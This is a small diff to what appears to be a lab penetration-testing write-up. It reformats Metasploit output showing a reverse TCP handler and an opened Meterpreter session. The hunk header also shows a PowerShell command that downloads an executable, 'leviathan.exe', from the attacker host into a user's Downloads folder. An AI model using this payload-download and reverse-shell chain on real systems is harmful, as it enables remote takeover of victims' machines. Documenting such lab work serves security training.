@@ -50,9 +50,9 @@ iwr -uri https://10.0.17.40:9001/leviathan.exe -o C:\Users\champuser\Downloads\l
 
 **Session Output Analysis:**
 Upon execution, the following session was established:
-`[*] Started reverse TCP handler on 10.0.17.40:14000`
-`[!] https://10.0.17.40:14000 handling request from 10.0.17.57; (UUID: 543o7fte) Without a database connected that payload UUID tracking will not work!
-`[*] Meterpreter session 2 opened (10.0.17.40:14000 -> 10.0.17.57:53088)`
+- [*] Started reverse TCP handler on 10.0.17.40:14000`
+- [!] https://10.0.17.40:14000 handling request from 10.0.17.57; (UUID: 543o7fte) Without a database connected that payload UUID tracking will not work!
+- [*] Meterpreter session 2 opened (10.0.17.40:14000 -> 10.0.17.57:53088)`
 
 ### Phase 2: Enumeration
 **Modules Executed:**
